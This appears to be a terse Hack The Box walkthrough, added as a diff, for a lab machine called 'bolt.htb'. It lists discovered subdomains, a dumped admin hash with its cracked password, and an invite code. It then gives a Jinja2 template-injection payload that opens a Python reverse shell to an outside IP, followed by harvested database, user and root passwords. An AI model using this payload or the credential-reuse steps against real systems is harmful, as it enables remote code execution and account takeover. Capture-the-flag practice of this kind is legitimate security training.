@@ -1,0 +1,31 @@
+--> mail.bolt.htb
+--> demo.bolt.htb
+download: db.sqlite3
+$ sqlitebrowser db.sqlite3
+user: admin@bolt.htb
+pass: $1$sm1RceCh$rSd3PygnS/6jlFDfF2J5q.
+pass: deadbolt
+
+demo.bolt.htb: new Account --> inv-Code: XNSS-HSJW-3NGU-8XTJ
+
+Payload:
+{% for x in ().__class__.__base__.__subclasses__() %}{% if "warning" in x.__name__ %}{{x()._module.__builtins__['__import__']('os').popen("python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"10.10.16.76\",4554));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\", \"-i\"]);'")}}{%endif%}{% endfor %}
+--> upload to profile
+--> link: mail.bolt.htb
+linpeas:
+'host' => 'localhost',
+            'port' => '3306',
+            'username' => 'passbolt',
+            'password' => 'rT2;jW7<eY8!dX8}pQ8%',
+            'database' => 'passboltdb',
+    'EmailTransport' => [
+            'host' => 'localhost',
+            'port' => 587,
+            'username' => null,
+            'password' => null,
+
+user: eddie
+pass: rT2;jW7<eY8!dX8}pQ8%
+
+user: root
+pass: Z(2rmxsNW(Z?3=p/9s
